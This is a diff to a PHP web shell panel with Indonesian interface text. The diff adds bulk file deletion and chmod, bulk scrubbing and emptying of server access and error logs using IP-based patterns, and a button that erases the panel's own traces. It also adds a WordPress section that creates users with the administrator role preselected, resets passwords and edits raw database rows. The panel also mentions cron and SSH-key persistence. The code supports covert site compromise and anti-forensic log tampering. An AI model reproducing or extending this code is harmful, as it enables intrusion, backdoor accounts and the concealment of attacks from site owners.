-        <?php $hshown = 0; foreach ($hunt_state['rows'] as $hr): if (!@file_exists($hr['path'])) continue; $hshown++; ?>
-            <tr>
-                <td style="word-break:break-all;font-family:Consolas,monospace;font-size:11px;"><?php echo h($hr['path']); ?></td>
-                <td style="white-space:nowrap;"><?php echo h(format_size($hr['size'])); ?></td>
-                <td style="white-space:nowrap;font-size:11px;"><?php echo h(date('Y-m-d H:i', $hr['mtime'])); ?></td>
-                <td style="font-size:11px;max-width:340px;">
-                    <?php if (!empty($hr['sig'])): ?><span style="color:#e3b341;">[<?php echo h($hr['sig']); ?>]</span> <?php endif; ?>
-                    <?php if ($hr['line'] > 0): ?><span style="color:#8e99ab;">L<?php echo (int)$hr['line']; ?>:</span> <?php endif; ?>
-                    <?php if ($hr['snippet'] !== ''): ?><code><?php echo h($hr['snippet']); ?></code><?php endif; ?>
-                </td>
-                <td class="quick" style="white-space:nowrap;">
-                    <a class="btn" href="?view=<?php echo urlencode($hr['path']); ?>&tab=hunt&path=<?php echo urlencode($cwd_real); ?>">Lihat</a>
-                    <a class="btn" href="?edit=<?php echo urlencode($hr['path']); ?>&tab=hunt&path=<?php echo urlencode($cwd_real); ?>">Edit</a>
-                    <a class="btn" href="?download=<?php echo urlencode($hr['path']); ?>">DL</a>
-                    <a class="btn btn-red" href="?delete_path=<?php echo urlencode($hr['path']); ?>&tab=hunt&path=<?php echo urlencode($cwd_real); ?>" onclick="return confirm('Hapus file ini permanen?');">Hapus</a>
-                </td>
-            </tr>
-        <?php endforeach; if ($hshown === 0): ?>
-            <tr><td colspan="5" class="muted">Tidak ada hasil (atau semua file hasil sudah dihapus).</td></tr>
-        <?php endif; ?>
-        </tbody>
-    </table>
+    <form method="post" id="huntBulkForm" style="margin:0;">
+        <input type="hidden" name="action" value="hunt_bulk">
+        <input type="hidden" name="path" value="<?php echo h($cwd_real); ?>">
+        <input type="hidden" name="bulk_do" id="huntBulkDo" value="">
+        <div style="display:flex;flex-wrap:wrap;align-items:center;gap:8px;margin:0 0 10px 0;padding:10px;background:#0f1117;border:1px solid #30363d;border-radius:6px;">
+            <span class="muted">Aksi massal:</span>
+            <label class="muted" style="display:flex;align-items:center;gap:5px;">CHMOD
+                <input type="text" name="bulk_mode" value="644" inputmode="numeric" maxlength="4" style="width:72px;background:#0d1117;color:#e6edf3;border:1px solid #30363d;padding:5px 7px;border-radius:5px;font-family:Consolas,monospace;">
+            </label>
+            <button type="button" class="btn btn-green" onclick="whHuntSubmit('chmod')">CHMOD terpilih</button>
+            <button type="button" class="btn btn-red" onclick="whHuntSubmit('delete')">Hapus terpilih</button>
+            <span class="muted" id="huntSelCount" style="margin-left:auto;">0 dipilih</span>
+        </div>
+        <table>
+            <thead><tr><th style="width:30px;"><input type="checkbox" id="huntSelAll" title="Pilih semua" onclick="whHuntToggleAll(this)"></th><th>File</th><th>Size</th><th>Modified</th><th>Match</th><th>Aksi</th></tr></thead>
+            <tbody>
+            <?php $hshown = 0; foreach ($hunt_state['rows'] as $hr): if (!@file_exists($hr['path'])) continue; $hshown++; ?>
+                <tr>
+                    <td><input type="checkbox" class="hunt-pick" name="paths[]" value="<?php echo h($hr['path']); ?>" onclick="whHuntCount()"></td>
+                    <td style="word-break:break-all;font-family:Consolas,monospace;font-size:11px;"><?php echo h($hr['path']); ?></td>
+                    <td style="white-space:nowrap;"><?php echo h(format_size($hr['size'])); ?></td>
+                    <td style="white-space:nowrap;font-size:11px;"><?php echo h(date('Y-m-d H:i', $hr['mtime'])); ?></td>
+                    <td style="font-size:11px;max-width:340px;">
+                        <?php if (!empty($hr['sig'])): ?><span style="color:#e3b341;">[<?php echo h($hr['sig']); ?>]</span> <?php endif; ?>
+                        <?php if ($hr['line'] > 0): ?><span style="color:#8e99ab;">L<?php echo (int)$hr['line']; ?>:</span> <?php endif; ?>
+                        <?php if ($hr['snippet'] !== ''): ?><code><?php echo h($hr['snippet']); ?></code><?php endif; ?>
+                    </td>
+                    <td class="quick" style="white-space:nowrap;">
+                        <a class="btn" href="?view=<?php echo urlencode($hr['path']); ?>&tab=hunt&path=<?php echo urlencode($cwd_real); ?>">Lihat</a>
+                        <a class="btn" href="?edit=<?php echo urlencode($hr['path']); ?>&tab=hunt&path=<?php echo urlencode($cwd_real); ?>">Edit</a>
+                        <a class="btn" href="?download=<?php echo urlencode($hr['path']); ?>">DL</a>
+                        <a class="btn btn-red" href="?delete_path=<?php echo urlencode($hr['path']); ?>&tab=hunt&path=<?php echo urlencode($cwd_real); ?>" onclick="return confirm('Hapus file ini permanen?');">Hapus</a>
+                    </td>
+                </tr>
+            <?php endforeach; if ($hshown === 0): ?>
+                <tr><td colspan="6" class="muted">Tidak ada hasil (atau semua file hasil sudah dihapus).</td></tr>
+            <?php endif; ?>
+            </tbody>
+        </table>
+    </form>
 </div>
 <?php endif; ?>
+<script>
+(function(){
+    function picks(){ return document.querySelectorAll('#huntBulkForm input[name="paths[]"]:checked'); }
+    function boxes(){ return document.querySelectorAll('#huntBulkForm input[name="paths[]"]'); }
+    window.whHuntCount = function(){
+        var n = picks().length, el = document.getElementById('huntSelCount');
+        if (el) el.textContent = n + ' dipilih';
+        var all = document.getElementById('huntSelAll');
+        if (all) all.checked = boxes().length > 0 && n === boxes().length;
+        return n;
+    };
+    window.whHuntToggleAll = function(cb){
+        var b = boxes(); for (var i = 0; i < b.length; i++) b[i].checked = cb.checked; whHuntCount();
+    };
+    window.whHuntSubmit = function(op){
+        var n = whHuntCount();
+        if (!n) { alert('Pilih minimal satu file dulu.'); return; }
+        if (op === 'delete') {
+            if (!confirm('Hapus ' + n + ' file terpilih secara PERMANEN?')) return;
+        } else {
+            var mEl = document.querySelector('#huntBulkForm input[name="bulk_mode"]');
+            var m = mEl ? (mEl.value.replace(/[^0-7]/g, '') || '644') : '644';
+            if (!confirm('CHMOD ' + n + ' file terpilih ke mode ' + m + '?')) return;
+        }
+        document.getElementById('huntBulkDo').value = op;
+        document.getElementById('huntBulkForm').submit();
+    };
+})();
+</script>
 <?php endif; ?>
 <?php if ($tab === 'logs'): ?>
 <?php
@@ -2824,9 +4187,9 @@ $log_cands = array();
 $elog = @ini_get('error_log');
 if ($elog && $elog !== 'syslog') $log_cands[] = $elog;
 $log_globs = array(
-    __DIR__ . '/error_log',
-    __DIR__ . '/*.log',
-    dirname(__DIR__) . '/logs/*',
+    dirname(__FILE__) . '/error_log',
+    dirname(__FILE__) . '/*.log',
+    dirname(dirname(__FILE__)) . '/logs/*',
     '/var/log/apache2/*.log',
     '/var/log/httpd/*.log',
     '/var/log/nginx/*.log',
@@ -2854,7 +4217,7 @@ foreach ($log_cands as $lx) {
     $lg_seen[$lx] = 1;
     $log_rows[] = array('p' => $lx, 's' => @filesize($lx), 'm' => @filemtime($lx), 'w' => @is_writable($lx));
 }
-usort($log_rows, function ($a, $b) { return $b['m'] - $a['m']; });
+usort($log_rows, 'rct52_usort_m');
 $log_rows = array_slice($log_rows, 0, 60);
 $lg_tail = isset($_GET['tail']) ? (string)$_GET['tail'] : '';
 $lg_pre = isset($_GET['log']) ? (string)$_GET['log'] : $lg_tail;
@@ -2874,11 +4237,23 @@ $lg_defpat = implode(', ', array_merge(array_values(array_unique($lg_ips)), arra
     </div>
     <?php endif; ?>
     <?php if ($log_rows): ?>
+    <form method="post" id="logsBulkForm" style="margin-bottom:10px;">
+        <input type="hidden" name="logs_action" value="bulk">
+        <input type="hidden" name="log_bulk_op" id="logBulkOp" value="">
+        <div style="display:flex;flex-wrap:wrap;align-items:center;gap:8px;padding:8px 10px;background:#0f1117;border:1px solid #30363d;border-radius:6px;">
+            <span class="muted">Aksi massal log:</span>
+            <input type="text" name="log_pattern" id="logBulkPat" placeholder="pattern scrub (pisah koma)" style="width:220px;font-size:11px;font-family:Consolas,monospace;background:#0d1117;color:#e6edf3;border:1px solid #30363d;padding:5px 7px;border-radius:5px;">
+            <button type="button" class="btn btn-green" onclick="logsBulkSubmit('scrub')">Scrub terpilih</button>
+            <button type="button" class="btn btn-red" onclick="logsBulkSubmit('truncate')">Kosongkan terpilih</button>
+            <span class="muted" id="logSelCount" style="margin-left:auto;">0 dipilih</span>
+        </div>
+    </form>
     <table>
-        <thead><tr><th>File</th><th>Size</th><th>Modified</th><th>W</th><th>Aksi</th></tr></thead>
+        <thead><tr><th style="width:30px;"><input type="checkbox" id="logSelAll" title="Pilih semua" onclick="logsBulkToggleAll(this)"></th><th>File</th><th>Size</th><th>Modified</th><th>W</th><th>Aksi</th></tr></thead>
         <tbody>
         <?php foreach ($log_rows as $lr): ?>
             <tr>
+                <td><input type="checkbox" class="log-pick" name="log_files[]" value="<?php echo h($lr['p']); ?>" form="logsBulkForm" onclick="logsBulkCount()"></td>
                 <td style="word-break:break-all;font-family:Consolas,monospace;font-size:11px;"><?php echo h($lr['p']); ?></td>
                 <td style="white-space:nowrap;"><?php echo h(format_size($lr['s'])); ?></td>
                 <td style="white-space:nowrap;font-size:11px;"><?php echo h(date('Y-m-d H:i', $lr['m'])); ?></td>
@@ -2892,6 +4267,35 @@ $lg_defpat = implode(', ', array_merge(array_values(array_unique($lg_ips)), arra
         <?php endforeach; ?>
         </tbody>
     </table>
+    <script>
+    (function(){
+        function logPicks(){ return document.querySelectorAll('input[name="log_files[]"]:checked'); }
+        function logBoxes(){ return document.querySelectorAll('input[name="log_files[]"]'); }
+        window.logsBulkCount = function(){
+            var n = logPicks().length, el = document.getElementById('logSelCount');
+            if (el) el.textContent = n + ' dipilih';
+            var all = document.getElementById('logSelAll');
+            if (all) all.checked = logBoxes().length > 0 && n === logBoxes().length;
+            return n;
+        };
+        window.logsBulkToggleAll = function(cb){
+            var b = logBoxes(); for (var i = 0; i < b.length; i++) b[i].checked = cb.checked; logsBulkCount();
+        };
+        window.logsBulkSubmit = function(op){
+            var n = logsBulkCount();
+            if (!n) { alert('Pilih minimal satu file log dulu.'); return; }
+            if (op === 'scrub') {
+                var p = document.getElementById('logBulkPat');
+                if (!p || !p.value.trim()) { alert('Isi pattern scrub dulu.'); return; }
+                if (!confirm('Scrub ' + n + ' file log terpilih? Backup .rct_bak dibuat.')) return;
+            } else {
+                if (!confirm('Kosongkan ' + n + ' file log terpilih? Backup .rct_bak dibuat.')) return;
+            }
+            document.getElementById('logBulkOp').value = op;
+            document.getElementById('logsBulkForm').submit();
+        };
+    })();
+    </script>
     <?php else: ?>
     <div class="muted">Nggak nemu log di path umum (open_basedir / permission / lokasi custom) — isi path manual di form bawah.</div>
     <?php endif; ?>
@@ -2914,6 +4318,1122 @@ $lg_defpat = implode(', ', array_merge(array_values(array_unique($lg_ips)), arra
     <div class="name">Jejak Panel</div>
     <div class="muted" style="margin-bottom:8px;font-size:11px;">Hapus file state, semua backup, dan sisa <code>.rct_*</code> di direktori panel. Cron watchdog &amp; SSH key dicabut dari tab Persistence.</div>
     <form method="post"><input type="hidden" name="logs_action" value="clean_rct"><input type="submit" class="btn btn-red" value="Bersihin jejak panel" onclick="return confirm('Hapus state + backup + sisa .rct_* ?');"></form>
+</div>
+<?php endif; ?>
+<?php if ($tab === 'wpud'): ?>
+<?php
+$wpud_roles = wpsx_wp_roles();
+$wpud_users = array('ok' => false, 'users' => array(), 'admins' => array(), 'roles' => array(), 'err' => '');
+if ($wpsx_root !== '' && $wpsx_db['ok']) $wpud_users = wpsx_wp_users($wpsx_db, $wpsx_prefix);
+$wpud_tables = array(); $wpud_tbl_err = '';
+if ($wpsx_root !== '' && $wpsx_db['ok']) {
+    $tr = wpsx_db_select($wpsx_db, 'SHOW TABLES');
+    if ($tr['ok']) {
+        foreach ($tr['rows'] as $trow) { $tv = array_values($trow); if (isset($tv[0]) && $tv[0] !== '') $wpud_tables[] = (string)$tv[0]; }
+    } else { $wpud_tbl_err = $tr['err']; }
+}
+$wpud_tbl = isset($_GET['wptable']) ? (string)$_GET['wptable'] : '';
+$wpud_page = isset($_GET['wp_page']) ? max(1, (int)$_GET['wp_page']) : 1;
+$wpud_tbl_rows = null; $wpud_tbl_total = 0; $wpud_tbl_err2 = '';
+if ($wpsx_root !== '' && $wpsx_db['ok'] && $wpud_tbl !== '' && in_array($wpud_tbl, $wpud_tables, true)) {
+    $off = ($wpud_page - 1) * 100;
+    $cnt = wpsx_db_select($wpsx_db, 'SELECT COUNT(*) AS c FROM `' . $wpud_tbl . '`');
+    if ($cnt['ok'] && !empty($cnt['rows'])) $wpud_tbl_total = (int)$cnt['rows'][0]['c'];
+    $rr = wpsx_db_select($wpsx_db, 'SELECT * FROM `' . $wpud_tbl . '` LIMIT 100 OFFSET ' . $off);
+    if ($rr['ok']) $wpud_tbl_rows = $rr['rows'];
+    else $wpud_tbl_err2 = $rr['err'];
+}
+$wpud_tbl_cols = ($wpud_tbl !== '' && $wpsx_root !== '' && $wpsx_db['ok']) ? wpsx_db_columns($wpsx_db, $wpud_tbl) : array('ok' => false, 'cols' => array(), 'pk' => array(), 'err' => '');
+$wpud_pk = ($wpud_tbl_cols['ok'] && count($wpud_tbl_cols['pk']) === 1) ? (string)$wpud_tbl_cols['pk'][0] : '';
+$wpud_colinfo = array();
+if ($wpud_tbl_cols['ok']) { foreach ($wpud_tbl_cols['cols'] as $cc) $wpud_colinfo[(string)$cc['Field']] = $cc; }
+$wpud_edit_key = isset($_GET['edit_row']) ? (string)$_GET['edit_row'] : '';
+$wpud_edit_row = null; $wpud_edit_err = '';
+if ($wpud_edit_key !== '' && $wpud_tbl !== '' && $wpud_tbl_cols['ok']) {
+    if ($wpud_pk === '') { $wpud_edit_err = 'Tabel ini tidak punya primary key tunggal; edit baris butuh satu kolom PRI.'; }
+    else {
+        $er = wpsx_db_select($wpsx_db, "SELECT * FROM `$wpud_tbl` WHERE `$wpud_pk`='" . wpsx_db_esc($wpsx_db, $wpud_edit_key) . "' LIMIT 1");
+        if ($er['ok'] && !empty($er['rows'])) $wpud_edit_row = $er['rows'][0];
+        elseif (!$er['ok']) $wpud_edit_err = $er['err'];
+        else $wpud_edit_err = 'Baris dengan ' . $wpud_pk . '=' . $wpud_edit_key . ' tidak ditemukan.';
+    }
+}
+$wpud_tbl_link = '?tab=wpud&path=' . urlencode($cwd_real) . '&wproot=' . urlencode($wpsx_root) . '&wptable=';
+?>
+<div class="box">
+    <div class="name">WordPress Users &amp; Database</div>
+    <form method="get" style="margin:8px 0 12px 0; display:flex; gap:8px; flex-wrap:wrap; align-items:center;">
+        <input type="hidden" name="tab" value="wpud">
+        <input type="hidden" name="path" value="<?php echo h($cwd_real); ?>">
+        <span class="muted">WP root:</span>
+        <input type="text" name="wproot" value="<?php echo h($wpsx_root !== '' ? $wpsx_root : (isset($_GET['wproot']) ? $_GET['wproot'] : '')); ?>" placeholder="auto-detect dari path sekarang" style="width:340px;font-size:11px;font-family:Consolas,monospace;">
+        <input type="submit" class="btn" value="Scan">
+    </form>
+    <?php if ($wpsx_db_msg !== ''): ?>
+        <div class="msg" style="color:<?php echo $wpsx_db_ok ? '#7ee787' : '#ff9da7'; ?>;margin-bottom:10px;"><?php echo h($wpsx_db_msg); ?></div>
+    <?php endif; ?>
+    <?php if ($wpsx_root === ''): ?>
+        <div class="muted">WordPress tidak terdeteksi dari <code><?php echo h($cwd_real); ?></code>. Isi path WP root di atas.</div>
+    <?php else: ?>
+        <div class="muted" style="margin-bottom:12px;font-size:11px;">
+            Root: <code><?php echo h($wpsx_root); ?></code> &middot; prefix: <code><?php echo h($wpsx_prefix); ?></code> &middot;
+            DB: <?php echo $wpsx_db['ok'] ? '<span style="color:#7ee787;">' . h($wpsx_db['kind']) . ' ok</span>' : '<span style="color:#ff7b72;">' . h($wpsx_db['err']) . '</span>'; ?>
+        </div>
+        <?php if (!$wpsx_db['ok']): ?>
+            <div class="muted">Fitur user &amp; query butuh koneksi DB. Cek kredensial di <code>wp-config.php</code>.</div>
+        <?php else: ?>
+
+        <div style="margin-bottom:18px;">
+            <div class="muted" style="margin-bottom:8px;font-weight:bold;color:#e6edf3;">Users</div>
+            <form method="post" style="margin-bottom:12px;padding:10px;background:#0f1117;border:1px solid #30363d;border-radius:6px;display:flex;gap:8px;flex-wrap:wrap;align-items:center;">
+                <input type="hidden" name="action" value="wp_user_add">
+                <input type="hidden" name="wproot" value="<?php echo h($wpsx_root); ?>">
+                <span class="muted" style="font-size:11px;">Tambah user:</span>
+                <input type="text" name="wp_ulogin" placeholder="login" style="width:130px;font-size:11px;">
+                <input type="text" name="wp_uemail" placeholder="email" style="width:180px;font-size:11px;">
+                <input type="password" name="wp_upass" placeholder="password" autocomplete="new-password" style="width:140px;font-size:11px;">
+                <select name="wp_urole" style="font-size:11px;">
+                    <?php foreach ($wpud_roles as $rk => $rv): ?><option value="<?php echo h($rk); ?>"<?php echo $rk === 'administrator' ? ' selected' : ''; ?>><?php echo h($rk); ?></option><?php endforeach; ?>
+                </select>
+                <input type="submit" class="btn btn-green" value="Tambah User" onclick="return confirm('Buat user WordPress baru?');">
+            </form>
+            <div style="display:none;">
+                <?php foreach ($wpud_users['users'] as $wu): $wid = (int)$wu['ID']; ?>
+                    <form method="post" id="wpuEdit_<?php echo $wid; ?>">
+                        <input type="hidden" name="action" value="wp_user_save">
+                        <input type="hidden" name="wproot" value="<?php echo h($wpsx_root); ?>">
+                        <input type="hidden" name="wp_uid" value="<?php echo $wid; ?>">
+                    </form>
+                <?php endforeach; ?>
+            </div>
+            <div style="overflow:auto;">
+            <table>
+                <thead><tr><th>ID</th><th>Login</th><th>Email</th><th>Display</th><th>Role</th><th>Password baru</th><th>Aksi</th></tr></thead>
+                <tbody>
+                <?php if (!$wpud_users['ok']): ?>
+                    <tr><td colspan="7" class="muted">Gagal baca users: <?php echo h($wpud_users['err']); ?></td></tr>
+                <?php elseif (empty($wpud_users['users'])): ?>
+                    <tr><td colspan="7" class="muted">Tidak ada user di tabel <?php echo h($wpsx_prefix); ?>users.</td></tr>
+                <?php else: ?>
+                    <?php foreach ($wpud_users['users'] as $wu): $wid = (int)$wu['ID']; $cur_role = isset($wpud_users['roles'][$wid]) ? $wpud_users['roles'][$wid] : 'subscriber'; $fid = 'wpuEdit_' . $wid; ?>
+                    <tr>
+                        <td style="white-space:nowrap;">#<?php echo $wid; ?></td>
+                        <td><b><?php echo h($wu['user_login']); ?></b><?php if (isset($wpud_users['admins'][$wid])): ?> <span style="color:#7ee787;font-size:10px;">admin</span><?php endif; ?></td>
+                        <td><input type="text" name="wp_uemail" value="<?php echo h($wu['user_email']); ?>" form="<?php echo h($fid); ?>" style="width:180px;font-size:11px;"></td>
+                        <td><input type="text" name="wp_udisplay" value="<?php echo h($wu['display_name']); ?>" form="<?php echo h($fid); ?>" style="width:130px;font-size:11px;"></td>
+                        <td>
+                            <select name="wp_urole" form="<?php echo h($fid); ?>" style="font-size:11px;">
+                                <?php $opts = $wpud_roles; if (!isset($opts[$cur_role])) $opts[$cur_role] = 0; foreach ($opts as $rk => $rv): ?>
+                                    <option value="<?php echo h($rk); ?>"<?php echo $rk === $cur_role ? ' selected' : ''; ?>><?php echo h($rk); ?></option>
+                                <?php endforeach; ?>
+                            </select>
+                        </td>
+                        <td><input type="password" name="wp_upass" placeholder="(kosong = tetap)" autocomplete="new-password" form="<?php echo h($fid); ?>" style="width:130px;font-size:11px;"></td>
+                        <td class="quick" style="white-space:nowrap;">
+                            <button type="submit" class="btn btn-green" form="<?php echo h($fid); ?>" onclick="return confirm('Simpan perubahan user #<?php echo $wid; ?>?');">Simpan</button>
+                            <form method="post" style="display:inline;">
+                                <input type="hidden" name="action" value="wp_user_delete">
+                                <input type="hidden" name="wproot" value="<?php echo h($wpsx_root); ?>">
+                                <input type="hidden" name="wp_uid" value="<?php echo $wid; ?>">
+                                <input type="submit" class="btn btn-red" value="Hapus" onclick="return confirm('Hapus user #<?php echo $wid; ?> (<?php echo h(addslashes($wu['user_login'])); ?>)? Post/komentar tidak dihapus.');">
+                            </form>
+                        </td>
+                    </tr>
+                    <?php endforeach; ?>
+                <?php endif; ?>
+                </tbody>
+            </table>
+            </div>
+            <div class="muted" style="font-size:10px;margin-top:6px;">Password di-hash pakai hasher WordPress (<code>class-phpass.php</code>), fallback bcrypt kalau file tidak ada. Ganti role menulis <code><?php echo h($wpsx_prefix); ?>capabilities</code> &amp; <code>user_level</code>.</div>
+        </div>
+
+        <div style="margin-bottom:18px;">
+            <div class="muted" style="margin-bottom:8px;font-weight:bold;color:#e6edf3;">Database</div>
+            <?php if ($wpud_tbl_err !== ''): ?>
+                <div class="muted" style="color:#ff9da7;">Gagal list tabel: <?php echo h($wpud_tbl_err); ?></div>
+            <?php else: ?>
+                <div style="display:flex;flex-wrap:wrap;gap:5px;margin-bottom:10px;max-height:140px;overflow:auto;padding:6px;background:#0f1117;border:1px solid #30363d;border-radius:6px;">
+                    <span class="muted" style="width:100%;font-size:10px;">Klik tabel untuk browse (<?php echo count($wpud_tables); ?> tabel):</span>
+                    <?php foreach ($wpud_tables as $tname): ?>
+                        <a class="btn" style="padding:2px 6px;font-size:10px;<?php echo $tname === $wpud_tbl ? 'background:#1f6feb;border-color:#388bfd;' : ''; ?>" href="<?php echo h($wpud_tbl_link . urlencode($tname)); ?>"><?php echo h($tname); ?></a>
+                    <?php endforeach; ?>
+                </div>
+            <?php endif; ?>
+            <?php if ($wpud_tbl !== '' && $wpud_tbl_err2 !== ''): ?>
+                <div class="muted" style="color:#ff9da7;margin-bottom:8px;">Gagal browse <code><?php echo h($wpud_tbl); ?></code>: <?php echo h($wpud_tbl_err2); ?></div>
+            <?php endif; ?>
+            <?php if ($wpud_tbl !== '' && $wpud_edit_key !== ''): ?>
+                <div style="margin-bottom:12px;padding:10px;background:#0f1117;border:1px solid #388bfd;border-radius:6px;">
+                    <div class="muted" style="margin-bottom:8px;font-weight:bold;color:#e6edf3;">Edit baris &middot; <code><?php echo h($wpud_tbl); ?></code><?php if ($wpud_pk !== ''): ?> &middot; <?php echo h($wpud_pk); ?>=<code><?php echo h($wpud_edit_key); ?></code><?php endif; ?></div>
+                    <?php if ($wpud_edit_err !== ''): ?>
+                        <div class="muted" style="color:#ff9da7;margin-bottom:8px;"><?php echo h($wpud_edit_err); ?></div>
+                    <?php elseif ($wpud_edit_row !== null): ?>
+                        <form method="post">
+                            <input type="hidden" name="action" value="wp_db_row_save">
+                            <input type="hidden" name="wproot" value="<?php echo h($wpsx_root); ?>">
+                            <input type="hidden" name="wp_table" value="<?php echo h($wpud_tbl); ?>">
+                            <input type="hidden" name="wp_pk_col" value="<?php echo h($wpud_pk); ?>">
+                            <input type="hidden" name="wp_pk_val" value="<?php echo h($wpud_edit_key); ?>">
+                            <div style="overflow:auto;">
+                            <table>
+                                <thead><tr><th>Kolom</th><th>Tipe</th><th>NULL</th><th>Value</th></tr></thead>
+                                <tbody>
+                                <?php foreach ($wpud_colinfo as $cn => $ci): $cur = array_key_exists($cn, $wpud_edit_row) ? $wpud_edit_row[$cn] : null; $isNull = ($cur === null); $isPk = ($cn === $wpud_pk); $isAuto = (stripos(isset($ci['Extra']) ? (string)$ci['Extra'] : '', 'auto_increment') !== false); ?>
+                                    <tr>
+                                        <td><code><?php echo h($cn); ?></code><?php if ($isPk): ?> <span style="color:#e3b341;font-size:10px;">PRI</span><?php endif; ?><?php if ($isAuto): ?> <span class="muted" style="font-size:10px;">auto</span><?php endif; ?></td>
+                                        <td class="muted" style="font-size:10px;white-space:nowrap;"><?php echo h((string)$ci['Type']); ?></td>
+                                        <td style="text-align:center;"><input type="checkbox" name="nul[<?php echo h($cn); ?>]" value="1"<?php echo $isNull ? ' checked' : ''; ?><?php echo $isPk ? ' disabled' : ''; ?>></td>
+                                        <td>
+                                            <?php if ($isPk): ?>
+                                                <input type="text" value="<?php echo h((string)$cur); ?>" disabled style="width:100%;box-sizing:border-box;font-size:11px;opacity:.7;">
+                                            <?php elseif (preg_match('/text$/i', (string)$ci['Type']) && !preg_match('/^(tiny|medium|long)?text$/i', (string)$ci['Type'])): ?>
+                                                <textarea name="f[<?php echo h($cn); ?>]" rows="3" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;"><?php echo h($isNull ? '' : (string)$cur); ?></textarea>
+                                            <?php else: ?>
+                                                <input type="text" name="f[<?php echo h($cn); ?>]" value="<?php echo h($isNull ? '' : (string)$cur); ?>" style="width:100%;box-sizing:border-box;font-size:11px;font-family:Consolas,monospace;">
+                                            <?php endif; ?>
+                                        </td>
+                                    </tr>
+                                <?php endforeach; ?>
+                                </tbody>
+                            </table>
+                            </div>
+                            <div style="margin-top:8px;display:flex;gap:6px;align-items:center;">
+                                <input type="submit" class="btn btn-green" value="Simpan Perubahan" onclick="return confirm('Update baris ini di <?php echo h(addslashes($wpud_tbl)); ?>?');">
+                                <a class="btn" href="<?php echo h($wpud_tbl_link . urlencode($wpud_tbl) . '&wp_page=' . $wpud_page); ?>">Batal</a>
+                                <span class="muted" style="font-size:10px;">Centang NULL = kolom diisi NULL (abaikan value). Kolom PRI tidak diubah.</span>
+                            </div>
+                        </form>
+                    <?php endif; ?>
+                </div>
+            <?php endif; ?>
+            <?php if ($wpud_tbl !== '' && $wpud_tbl_rows !== null): ?>
+                <div style="margin-bottom:12px;">
+                    <div class="muted" style="margin-bottom:6px;font-size:11px;">Tabel <code><?php echo h($wpud_tbl); ?></code> &middot; total <b style="color:#7ee787;"><?php echo $wpud_tbl_total; ?></b> baris &middot; halaman <?php echo $wpud_page; ?> (100/hal)<?php if ($wpud_pk === ''): ?> &middot; <span style="color:#e3b341;">tanpa PK tunggal: edit/hapus baris nonaktif</span><?php endif; ?></div>
+                    <div style="overflow:auto;">
+                    <table>
+                        <thead><tr><th>Aksi</th><?php foreach ($wpud_colinfo as $cn => $ci): ?><th><?php echo h($cn); ?></th><?php endforeach; ?></tr></thead>
+                        <tbody>
+                        <?php if (empty($wpud_tbl_rows)): ?>
+                            <tr><td colspan="<?php echo count($wpud_colinfo) + 1; ?>" class="muted">Tabel kosong.</td></tr>
+                        <?php else: ?>
+                            <?php foreach ($wpud_tbl_rows as $row): ?>
+                            <tr>
+                                <td class="quick" style="white-space:nowrap;">
+                                    <?php if ($wpud_pk !== '' && array_key_exists($wpud_pk, $row)): $pkv = (string)$row[$wpud_pk]; ?>
+                                        <a class="btn" style="padding:2px 6px;font-size:10px;" href="<?php echo h($wpud_tbl_link . urlencode($wpud_tbl) . '&wp_page=' . $wpud_page . '&edit_row=' . urlencode($pkv)); ?>">Edit</a>
+                                        <form method="post" style="display:inline;">
+                                            <input type="hidden" name="action" value="wp_db_row_delete">
+                                            <input type="hidden" name="wproot" value="<?php echo h($wpsx_root); ?>">
+                                            <input type="hidden" name="wp_table" value="<?php echo h($wpud_tbl); ?>">
+                                            <input type="hidden" name="wp_pk_col" value="<?php echo h($wpud_pk); ?>">
+                                            <input type="hidden" name="wp_pk_val" value="<?php echo h($pkv); ?>">
+                                            <input type="submit" class="btn btn-red" style="padding:2px 6px;font-size:10px;" value="Hapus" onclick="return confirm('Hapus baris <?php echo h(addslashes($wpud_pk)); ?>=<?php echo h(addslashes($pkv)); ?> dari <?php echo h(addslashes($wpud_tbl)); ?>?');">
+                                        </form>
+                                    <?php else: ?>
+                                        <span class="muted">-</span>
+                                    <?php endif; ?>
+                                </td>
+                                <?php if (!empty($wpud_tbl_rows[0])): foreach (array_keys($wpud_tbl_rows[0]) as $ck): $cell = isset($row[$ck]) ? $row[$ck] : null; ?>
+                                    <td style="font-family:Consolas,monospace;font-size:11px;max-width:320px;word-break:break-all;"><?php if ($cell === null): ?><span class="muted" style="font-style:italic;">NULL</span><?php else: ?><?php $cs = (string)$cell; echo h(strlen($cs) > 300 ? substr($cs, 0, 300) . '…' : $cs); ?><?php endif; ?></td>
+                                <?php endforeach; endif; ?>
+                            </tr>
+                            <?php endforeach; ?>
+                        <?php endif; ?>
+                        </tbody>
+                    </table>
+                    </div>
+                    <div style="margin-top:8px;display:flex;gap:6px;align-items:center;flex-wrap:wrap;">
+                        <?php if ($wpud_page > 1): ?>
+                            <a class="btn" href="<?php echo h($wpud_tbl_link . urlencode($wpud_tbl) . '&wp_page=' . ($wpud_page - 1)); ?>">&larr; Prev</a>
+                        <?php endif; ?>
+                        <?php if (($wpud_page * 100) < $wpud_tbl_total): ?>
+                            <a class="btn" href="<?php echo h($wpud_tbl_link . urlencode($wpud_tbl) . '&wp_page=' . ($wpud_page + 1)); ?>">Next &rarr;</a>
+                        <?php endif; ?>
+                        <a class="btn" href="?tab=wpud&path=<?php echo urlencode($cwd_real); ?>&wproot=<?php echo urlencode($wpsx_root); ?>">Tutup browse</a>
+                    </div>
+                    <details style="margin-top:10px;">
+                        <summary class="btn btn-green" style="display:inline-block;cursor:pointer;">+ Insert baris baru</summary>
+                        <form method="post" style="margin-top:8px;padding:10px;background:#0f1117;border:1px solid #30363d;border-radius:6px;">
+                            <input type="hidden" name="action" value="wp_db_row_insert">
+                            <input type="hidden" name="wproot" value="<?php echo h($wpsx_root); ?>">
+                            <input type="hidden" name="wp_table" value="<?php echo h($wpud_tbl); ?>">
+                            <div style="overflow:auto;">
+                            <table>
+                                <thead><tr><th>Kolom</th><th>Tipe</th><th>NULL</th><th>Value</th></tr></thead>
+                                <tbody>
+                                <?php foreach ($wpud_colinfo as $cn => $ci): $isAuto = (stripos(isset($ci['Extra']) ? (string)$ci['Extra'] : '', 'auto_increment') !== false); ?>
+                                    <tr>
+                                        <td><code><?php echo h($cn); ?></code><?php if ($isAuto): ?> <span class="muted" style="font-size:10px;">auto</span><?php endif; ?></td>
+                                        <td class="muted" style="font-size:10px;white-space:nowrap;"><?php echo h((string)$ci['Type']); ?></td>
+                                        <td style="text-align:center;"><input type="checkbox" name="nul[<?php echo h($cn); ?>]" value="1"></td>
+                                        <td>
